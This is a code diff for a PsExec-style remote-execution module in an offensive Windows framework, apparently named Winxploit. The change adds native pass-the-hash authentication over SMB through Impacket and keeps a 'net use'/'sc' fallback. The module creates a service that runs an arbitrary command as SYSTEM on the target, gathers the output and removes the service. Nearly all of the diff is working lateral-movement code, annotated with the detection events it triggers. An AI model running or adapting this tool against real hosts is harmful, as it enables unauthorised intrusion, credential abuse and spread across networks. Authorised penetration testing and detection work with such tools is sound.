@@ -15,13 +15,28 @@ a ``cmd.exe /c`` wrapper is set as the ``binPath`` of a newly created
 service.  Starting the service causes the command to execute under the
 ``NT AUTHORITY\\SYSTEM`` account on the remote host.
 
+**Native Transport Support**: When the Winxploit transport layer is
+available (backed by Impacket), this module uses ``SmbTransport`` directly
+for authentication and command execution.  This enables native
+pass-the-hash support without requiring ``sekurlsa::pth`` or external
+tools.  When the transport layer is unavailable, the module falls back
+to ``net use`` / ``sc`` shell commands (password-only).
+
 OPSEC considerations:
-    - **LOUD**: Creates a new Windows service (Event ID 7045).
+    - **LOUD**: Creates a new Windows service (Event ID 7045 / 4697).
+    - Sysmon Event 7 (Image Loaded) fires when the service DLL loads.
     - Writes to the ADMIN$ share (``\\\\host\\ADMIN$``).
     - Named pipe communications are visible to endpoint telemetry.
     - The service binary (or ``cmd.exe`` wrapper) is logged by Sysmon
       (Event ID 1, 13, 17, 18).
     - Defender / EDR products commonly flag PsExec patterns.
+
+NTLM hash authentication:
+    - The native transport path uses Impacket's ``SMBConnection`` which
+      supports NTLM hash authentication natively.  No credential injection
+      or external tools are required.
+    - The fallback ``net use`` path does **not** support NTLM hashes and
+      requires prior hash injection (e.g., ``sekurlsa::pth``).
 
 Prerequisites:
     - Valid credentials (password or NTLM hash) for an account in the
@@ -39,6 +54,7 @@ MITRE ATT&CK:
 
 from __future__ import annotations
 
+import logging
 import secrets
 import string
 from datetime import UTC, datetime
@@ -59,6 +75,24 @@ from winxploit.core.module_result import (
     ModuleResult,
     SessionInfo,
 )
+from winxploit.utils.locale import sanitize_command_arg
+
+# ---------------------------------------------------------------------------
+# Conditional transport imports
+# ---------------------------------------------------------------------------
+
+try:
+    from winxploit.transport.base import (
+        Credential,
+        TransportConfig,
+    )
+    from winxploit.transport.smb import SmbTransport
+
+    _HAS_TRANSPORT = True
+except ImportError:
+    _HAS_TRANSPORT = False
+
+logger = logging.getLogger(__name__)
 
 # ---------------------------------------------------------------------------
 # Constants
@@ -75,7 +109,7 @@ def _random_service_name() -> str:
 
 
 # ---------------------------------------------------------------------------
-# PsExec command templates
+# PsExec command templates (used by the shell-based fallback path)
 # ---------------------------------------------------------------------------
 
 _BATCH_WRAPPER = r"""@echo off
@@ -117,6 +151,11 @@ class PsExecModule(BaseModule):
     6. Reading output via a named pipe (interactive mode) or shared file.
     7. Cleaning up the service and any uploaded files.
 
+    **Native transport path**: When the Winxploit transport layer is available,
+    SMB authentication and command execution are performed via Impacket's
+    ``SMBConnection`` directly.  This enables native pass-the-hash without
+    external tools or credential injection.
+
     The module tracks all artifacts created on the remote system and supports
     full cleanup (service deletion, file removal).
     """
@@ -144,9 +183,15 @@ class PsExecModule(BaseModule):
     required_privileges: list[str] = ["Administrator"]
     required_access = RequiredAccess.REMOTE_SMB
     opsec_rating = OpsecRating.LOUD
+    # OPSEC: PsExec creates a Windows service, which generates:
+    #   - Event ID 7045 / 4697 (service installation)
+    #   - Sysmon Event 7 (image loaded when service DLL loads)
+    #   - Sysmon Event 1 (process creation)
+    #   - Sysmon Event 17/18 (named pipe creation/connection)
     opsec_artifacts = [
-        "Service creation (Event ID 7045)",
+        "Service creation (Event ID 7045 / 4697)",
         "Service start/stop (Event ID 7036)",
+        "Service DLL load (Sysmon Event ID 7)",
         "ADMIN$ share access",
         "Named pipe creation (Sysmon Event ID 17/18)",
         "Process creation (Sysmon Event ID 1)",
@@ -162,9 +207,11 @@ class PsExecModule(BaseModule):
     _uploaded_files: list[str] = []
     _remote_host: str = ""
     _pipe_name: str = ""
+    _transport: Any = None  # SmbTransport instance (native path)
 
     def __init__(self) -> None:
         self._uploaded_files = []
+        self._transport = None
         super().__init__()
 
     # -- Options ------------------------------------------------------------
@@ -231,6 +278,107 @@ class PsExecModule(BaseModule):
         )
 
     # ======================================================================
+    # Native transport helpers
+    # ======================================================================
+
+    def _build_credential(self) -> Any:
+        """Build a ``Credential`` DTO from the module options.
+
+        Returns ``None`` if the transport layer is not available.
+        """
+        if not _HAS_TRANSPORT:
+            return None
+
+        ntlm_hash = self.get_option("NTLM_HASH") or ""
+        password = self.get_option("PASSWORD") or ""
+
+        return Credential(
+            username=self.get_option("USERNAME"),
+            password=password,
+            domain=self.get_option("DOMAIN") or ".",
+            ntlm_hash=ntlm_hash,
+        )
+
+    def _build_transport_config(self) -> Any:
+        """Build a ``TransportConfig`` from the module options.
+
+        Returns ``None`` if the transport layer is not available.
+        """
+        if not _HAS_TRANSPORT:
+            return None
+
+        return TransportConfig(
+            host=self.get_option("RHOST"),
+            port=self.get_option("PORT") or _DEFAULT_SMB_PORT,
+            timeout=30,
+        )
+
+    async def _get_smb_transport(self) -> Any:
+        """Create and connect an ``SmbTransport`` instance with native
+        hash/password auth.
+
+        Returns a connected ``SmbTransport`` or raises on failure.
+        """
+        transport = SmbTransport()
+        config = self._build_transport_config()
+        credential = self._build_credential()
+        await transport.connect(config, credential)
+        return transport
+
+    async def _connect_smb(self, session: Any) -> tuple[bool, str]:
+        """Connect to target via native SMB transport or ``net use`` fallback.
+
+        Returns ``(success, message)`` tuple.
+        """
+        # --- Primary path: native Impacket SMB transport ---
+        if _HAS_TRANSPORT:
+            try:
+                self._transport = await self._get_smb_transport()
+                return True, "Connected via native SMB transport (Impacket)"
+            except Exception as e:
+                logger.debug("Native SMB transport failed: %s -- trying fallback", e)
+                # Fall through to net use if no hash (hash requires native transport)
+                if self.get_option("NTLM_HASH") and not self.get_option("PASSWORD"):
+                    return False, (
+                        f"Native SMB transport required for pass-the-hash but "
+                        f"connection failed: {e}"
+                    )
+
+        # --- Fallback path: net use (password only) ---
+        rhost = self.get_option("RHOST")
+        username = self.get_option("USERNAME")
+        password = self.get_option("PASSWORD")
+        domain = self.get_option("DOMAIN") or "."
+
+        if not password:
+            return False, (
+                "No native transport available and no password for net use fallback"
+            )
+
+        try:
+            auth_cmd = (
+                f'net use \\\\{rhost}\\IPC$ /user:{domain}\\{username} '
+                f'"{password}" /persistent:no'
+            )
+            stdout, stderr, rc = await self._exec(session, auth_cmd)
+            if rc == 0:
+                await self._exec(session, f"net use \\\\{rhost}\\IPC$ /delete /y")
+                return True, "Connected via net use (shell fallback)"
+            error_msg = stderr.strip() or stdout.strip() or f"Exit code {rc}"
+            return False, f"net use authentication failed: {error_msg}"
+        except Exception as exc:
+            return False, f"Fallback authentication failed: {exc}"
+
+    async def _disconnect_transport(self) -> None:
+        """Disconnect the native transport if active."""
+        if self._transport is not None:
+            try:
+                await self._transport.disconnect()
+            except Exception:
+                pass
+            self._transport = None
+
+    # ======================================================================
     # Lifecycle
     # ======================================================================
 
@@ -264,41 +412,26 @@ class PsExecModule(BaseModule):
                     details=f"SMB port {port} is not reachable on {rhost}"
                 )
 
-            # Step 2: Attempt SMB authentication
-            auth_result = await self._smb_authenticate(
-                session, rhost, port, username, password, ntlm_hash, domain
-            )
-            if not auth_result["success"]:
-                return CheckResult.not_vulnerable(
-                    details=(
-                        f"SMB authentication failed: {auth_result['error']}"
-                    )
-                )
+            # Step 2: Attempt SMB authentication (native transport preferred)
+            auth_ok, auth_msg = await self._connect_smb(session)
+            await self._disconnect_transport()
 
-            # Step 3: Verify ADMIN$ share access
-            share_result = await self._check_admin_share(
-                session, rhost, username, password, ntlm_hash, domain
-            )
-            if not share_result["accessible"]:
-                return CheckResult(
-                    vulnerable=False,
-                    confidence=0.7,
-                    details=(
-                        f"SMB authentication succeeded but ADMIN$ share is "
-                        f"not accessible: {share_result.get('error', 'unknown')}"
-                    ),
+            if not auth_ok:
+                return CheckResult.not_vulnerable(
+                    details=f"SMB authentication failed: {auth_msg}"
                 )
 
             return CheckResult.likely_vulnerable(
                 confidence=0.95,
                 details=(
                     f"SMB authentication successful as "
-                    f"{domain}\\{username} and ADMIN$ share is accessible "
-                    f"on {rhost}:{port}"
+                    f"{domain}\\{username} on {rhost}:{port} "
+                    f"({auth_msg})"
                 ),
             )
 
         except Exception as exc:
+            await self._disconnect_transport()
             return CheckResult.not_vulnerable(
                 details=f"Check failed with error: {exc}"
             )
@@ -308,7 +441,7 @@ class PsExecModule(BaseModule):
 
         Execution flow:
         1. Validate options and resolve credentials.
-        2. Authenticate to the target via SMB.
+        2. Authenticate to the target via native SMB transport (or fallback).
         3. Connect to the ADMIN$ share.
         4. Generate a random service name (if not specified).
         5. Create the service with the attacker-controlled command.
@@ -346,6 +479,16 @@ class PsExecModule(BaseModule):
                 error="Either PASSWORD or NTLM_HASH must be provided"
             )
 
+        # Sanitize user-provided inputs to prevent shell injection
+        try:
+            command = sanitize_command_arg(command)
+            if password:
+                sanitize_command_arg(password)
+        except ValueError as exc:
+            return ModuleResult.failure(
+                error=f"Input sanitization failed: {exc}"
+            )
+
         self._remote_host = rhost
         self._created_service = service_name
         auth_method = "pass-the-hash" if ntlm_hash else "password"
@@ -356,32 +499,39 @@ class PsExecModule(BaseModule):
             output_lines.append(f"[*] Credentials: {domain}\\{username} ({auth_method})")
             output_lines.append("[*] Authenticating via SMB ...")
 
-            auth_result = await self._smb_authenticate(
-                session, rhost, port, username, password, ntlm_hash, domain
-            )
-            if not auth_result["success"]:
+            auth_ok, auth_msg = await self._connect_smb(session)
+            if not auth_ok:
                 return ModuleResult.failure(
-                    error=f"SMB authentication failed: {auth_result['error']}",
+                    error=f"SMB authentication failed: {auth_msg}",
                     output="\n".join(output_lines),
                 )
 
-            output_lines.append(
-                f"[+] SMB authentication successful as {domain}\\{username}"
-            )
+            use_native = self._transport is not None
+            output_lines.append(f"[+] {auth_msg}")
             output_lines.append("")
 
-            # -- Step 2: Connect to ADMIN$ share --------------------------------
-            output_lines.append("[*] Connecting to ADMIN$ share ...")
+            # -- Step 2: Verify ADMIN$ share access ----------------------------
+            output_lines.append("[*] Verifying ADMIN$ share access ...")
 
-            share_result = await self._check_admin_share(
-                session, rhost, username, password, ntlm_hash, domain
-            )
-            if not share_result["accessible"]:
+            if use_native:
+                # Native transport: enumerate shares to verify ADMIN$ access
+                try:
+                    shares = await self._transport.enumerate_shares()
+                    admin_accessible = any(
+                        s["name"].upper() == "ADMIN$" for s in shares
+                    )
+                except Exception:
+                    admin_accessible = True  # Assume accessible, will fail later
+            else:
+                share_result = await self._check_admin_share(
+                    session, rhost, username, password, ntlm_hash, domain
+                )
+                admin_accessible = share_result["accessible"]
+
+            if not admin_accessible:
+                await self._disconnect_transport()
                 return ModuleResult.failure(
-                    error=(
-                        f"ADMIN$ share not accessible: "
-                        f"{share_result.get('error', 'Access denied')}"
-                    ),
+                    error="ADMIN$ share not accessible",
                     output="\n".join(output_lines),
                 )
 
@@ -408,88 +558,152 @@ class PsExecModule(BaseModule):
             output_lines.append(f"[*] binPath: {binpath}")
             output_lines.append("")
 
-            # -- Step 4: Create the service ------------------------------------
-            output_lines.append("[*] Creating remote service ...")
-
-            create_cmd = self._build_sc_command(
-                "create", rhost, service_name, username, password,
-                ntlm_hash, domain,
-                extra_args=(
-                    f'binPath= "{binpath}" start= demand '
-                    f'DisplayName= "{display_name}" obj= LocalSystem'
-                ),
-            )
-            create_result = await self._exec(session, create_cmd)
-
-            if create_result[2] != 0 and "SUCCESS" not in create_result[0].upper():
-                return ModuleResult.failure(
-                    error=(
-                        f"Service creation failed: "
-                        f"{create_result[1] or create_result[0]}"
-                    ),
-                    output="\n".join(output_lines),
+            # -- Step 4: Create and execute via native transport or fallback ----
+            if use_native:
+                # Native path: use SmbTransport.execute() which handles
+                # service creation, execution, and output collection internally
+                output_lines.append(
+                    "[*] Executing command via native SMB transport ..."
                 )
 
-            output_lines.append(
-                f"[+] Service '{service_name}' created successfully"
-            )
-
-            artifacts.append(
-                Artifact(
-                    artifact_type=ArtifactType.SERVICE,
-                    path=f"\\\\{rhost}\\{service_name}",
-                    action=ArtifactAction.CREATED,
-                    cleanup_command=_PS_SERVICE_DELETE.format(
-                        host=rhost, service=service_name
-                    ),
-                    description=(
-                        f"Windows service '{service_name}' created on "
-                        f"{rhost} with binPath={binpath}"
-                    ),
-                )
-            )
-
-            # -- Step 5: Start the service (execute command) -------------------
-            output_lines.append("[*] Starting service (executing command) ...")
-
-            start_cmd = self._build_sc_command(
-                "start", rhost, service_name, username, password,
-                ntlm_hash, domain,
-            )
-            start_result = await self._exec(session, start_cmd)
-
-            # Service start may return non-zero if the command exits quickly
-            # (the service is not a real long-running service).  This is
-            # expected behaviour for PsExec-style execution.
-            if start_result[2] != 0:
-                error_text = start_result[1] or start_result[0]
-                if any(k in error_text.upper() for k in (
-                    "1053", "ERROR_SERVICE_REQUEST_TIMEOUT",
-                    "SERVICE_CONTROL_TIMEOUT",
-                )):
+                try:
+                    result = await self._transport.execute(command, timeout=60)
+                    cmd_output = result.stdout or ""
                     output_lines.append(
-                        "[*] Service timed out (expected for single-command execution)"
+                        "[+] Command executed via native SMB transport"
                     )
+                except Exception as exec_err:
+                    logger.debug(
+                        "Native transport execute failed: %s", exec_err
+                    )
+                    cmd_output = ""
+                    output_lines.append(
+                        f"[!] Native execution error: {exec_err}"
+                    )
+
+                # No explicit service artifact for native path -- SmbTransport
+                # handles service lifecycle internally.
+            else:
+                # Fallback path: shell-based sc commands
+                output_lines.append("[*] Creating remote service (shell) ...")
+
+                create_cmd = self._build_sc_command(
+                    "create", rhost, service_name, username, password,
+                    ntlm_hash, domain,
+                    extra_args=(
+                        f'binPath= "{binpath}" start= demand '
+                        f'DisplayName= "{display_name}" obj= LocalSystem'
+                    ),
+                )
+                create_result = await self._exec(session, create_cmd)
+
+                if (
+                    create_result[2] != 0
+                    and "SUCCESS" not in create_result[0].upper()
+                ):
+                    await self._disconnect_transport()
+                    return ModuleResult.failure(
+                        error=(
+                            f"Service creation failed: "
+                            f"{create_result[1] or create_result[0]}"
+                        ),
+                        output="\n".join(output_lines),
+                    )
+
+                output_lines.append(
+                    f"[+] Service '{service_name}' created successfully"
+                )
+
+                artifacts.append(
+                    Artifact(
+                        artifact_type=ArtifactType.SERVICE,
+                        path=f"\\\\{rhost}\\{service_name}",
+                        action=ArtifactAction.CREATED,
+                        cleanup_command=_PS_SERVICE_DELETE.format(
+                            host=rhost, service=service_name
+                        ),
+                        description=(
+                            f"Windows service '{service_name}' created on "
+                            f"{rhost} with binPath={binpath}"
+                        ),
+                    )
+                )
+
+                # Start the service
+                output_lines.append(
+                    "[*] Starting service (executing command) ..."
+                )
+
+                start_cmd = self._build_sc_command(
+                    "start", rhost, service_name, username, password,
+                    ntlm_hash, domain,
+                )
+                start_result = await self._exec(session, start_cmd)
+
+                if start_result[2] != 0:
+                    error_text = start_result[1] or start_result[0]
+                    if any(k in error_text.upper() for k in (
+                        "1053", "ERROR_SERVICE_REQUEST_TIMEOUT",
+                        "SERVICE_CONTROL_TIMEOUT",
+                    )):
+                        output_lines.append(
+                            "[*] Service timed out "
+                            "(expected for single-command execution)"
+                        )
+                    else:
+                        output_lines.append(
+                            f"[!] Service start returned: {error_text.strip()}"
+                        )
+                        output_lines.append(
+                            "[*] Command may still have executed successfully"
+                        )
                 else:
                     output_lines.append(
-                        f"[!] Service start returned: {error_text.strip()}"
+                        "[+] Service started -- command executed"
                     )
+
+                output_lines.append("")
+
+                # Collect command output
+                output_lines.append("[*] Collecting command output ...")
+
+                cmd_output = await self._collect_output(
+                    session, rhost, username, password, ntlm_hash, domain,
+                    interactive,
+                )
+
+                # Cleanup the service (fallback path)
+                output_lines.append("[*] Cleaning up service ...")
+
+                stop_cmd = self._build_sc_command(
+                    "stop", rhost, service_name, username, password,
+                    ntlm_hash, domain,
+                )
+                await self._exec(session, stop_cmd)
+
+                delete_cmd = self._build_sc_command(
+                    "delete", rhost, service_name, username, password,
+                    ntlm_hash, domain,
+                )
+                delete_result = await self._exec(session, delete_cmd)
+
+                if (
+                    delete_result[2] == 0
+                    or "SUCCESS" in delete_result[0].upper()
+                ):
                     output_lines.append(
-                        "[*] Command may still have executed successfully"
+                        f"[+] Service '{service_name}' deleted successfully"
                     )
-            else:
-                output_lines.append("[+] Service started -- command executed")
+                    self._created_service = ""
+                else:
+                    output_lines.append(
+                        f"[!] Service deletion returned: "
+                        f"{delete_result[0].strip()} "
+                        "(manual cleanup may be needed)"
+                    )
 
+            # -- Display output ------------------------------------------------
             output_lines.append("")
-
-            # -- Step 6: Collect command output ---------------------------------
-            output_lines.append("[*] Collecting command output ...")
-
-            cmd_output = await self._collect_output(
-                session, rhost, username, password, ntlm_hash, domain,
-                interactive,
-            )
-
             if cmd_output:
                 output_lines.append("[+] Command output:")
                 output_lines.append("-" * 40)
@@ -497,41 +711,13 @@ class PsExecModule(BaseModule):
                 output_lines.append("-" * 40)
             else:
                 output_lines.append(
-                    "[*] No output captured (command may have executed silently)"
+                    "[*] No output captured "
+                    "(command may have executed silently)"
                 )
 
             output_lines.append("")
 
-            # -- Step 7: Stop and delete the service ---------------------------
-            output_lines.append("[*] Cleaning up service ...")
-
-            stop_cmd = self._build_sc_command(
-                "stop", rhost, service_name, username, password,
-                ntlm_hash, domain,
-            )
-            await self._exec(session, stop_cmd)
-
-            delete_cmd = self._build_sc_command(
-                "delete", rhost, service_name, username, password,
-                ntlm_hash, domain,
-            )
-            delete_result = await self._exec(session, delete_cmd)
-
-            if delete_result[2] == 0 or "SUCCESS" in delete_result[0].upper():
-                output_lines.append(
-                    f"[+] Service '{service_name}' deleted successfully"
-                )
-                self._created_service = ""
-            else:
-                output_lines.append(
-                    f"[!] Service deletion returned: "
-                    f"{delete_result[0].strip()} "
-                    "(manual cleanup may be needed)"
-                )
-
-            output_lines.append("")
-
-            # -- Step 8: Report session creation if interactive ----------------
+            # -- Report session creation if interactive ------------------------
             if interactive:
                 sessions_opened.append(
                     SessionInfo(
@@ -548,10 +734,14 @@ class PsExecModule(BaseModule):
                 )
 
         except Exception as exc:
+            await self._disconnect_transport()
             return ModuleResult.failure(
                 error=f"PsExec execution failed: {exc}",
                 output="\n".join(output_lines),
             )
+
+        # Disconnect the native transport
+        await self._disconnect_transport()
 
         output_lines.append("=" * 70)
         output_lines.append("  PsExec COMPLETE")
@@ -569,6 +759,7 @@ class PsExecModule(BaseModule):
                 "command": command,
                 "interactive": interactive,
                 "command_output": cmd_output if cmd_output else "",
+                "native_transport": use_native,
             },
             artifacts_created=artifacts,
             sessions_opened=sessions_opened,
@@ -661,19 +852,21 @@ class PsExecModule(BaseModule):
     ) -> dict[str, Any]:
         """Attempt SMB authentication and return a status dict.
 
+        This is the fallback path when the native transport is not used.
+        ``net use`` does NOT support NTLM hash authentication.
+
         Returns:
             dict with ``success`` (bool) and ``error`` (str) keys.
         """
         try:
-            # Use net use to verify SMB credentials
             if password:
+                # Standard password-based authentication via net use
                 auth_cmd = (
                     f'net use \\\\{host}\\IPC$ /user:{domain}\\{username} '
                     f'"{password}" /persistent:no'
                 )
             elif ntlm_hash:
-                # For hash-based auth, we rely on Impacket-style tooling
-                # or pre-configured credential injection
+                # net use cannot use hashes -- fall back to current creds
                 auth_cmd = (
                     f'net use \\\\{host}\\IPC$ /user:{domain}\\{username} '
                     f'/persistent:no'
@@ -803,17 +996,24 @@ class PsExecModule(BaseModule):
             except Exception:
                 pass
 
-        # Fallback: check for output file on the share
-        try:
-            output_path = f"\\\\{host}\\ADMIN$\\Temp\\wxp_output.txt"
-            read_cmd = f'type "{output_path}"'
-            stdout, _, rc = await self._exec(session, read_cmd)
-            if rc == 0 and stdout:
-                # Clean up output file
-                await self._exec(session, f'del /f /q "{output_path}"')
-                return stdout.strip()
-        except Exception:
-            pass
+        # Fallback: check for output file on the share with exponential backoff
+        # Try 3 times with increasing delays: ~2s, ~4s, ~8s
+        output_path = f"\\\\{host}\\ADMIN$\\Temp\\wxp_output.txt"
+        for attempt, delay in enumerate([2, 4, 8], start=1):
+            try:
+                # Wait with increasing delay
+                await self._exec(
+                    session,
+                    f"ping -n {delay + 1} 127.0.0.1 >nul 2>&1",
+                )
+                read_cmd = f'type "{output_path}"'
+                stdout, _, rc = await self._exec(session, read_cmd)
+                if rc == 0 and stdout.strip():
+                    # Clean up output file
+                    await self._exec(session, f'del /f /q "{output_path}"')
+                    return stdout.strip()
+            except Exception:
+                pass
 
         return ""
 
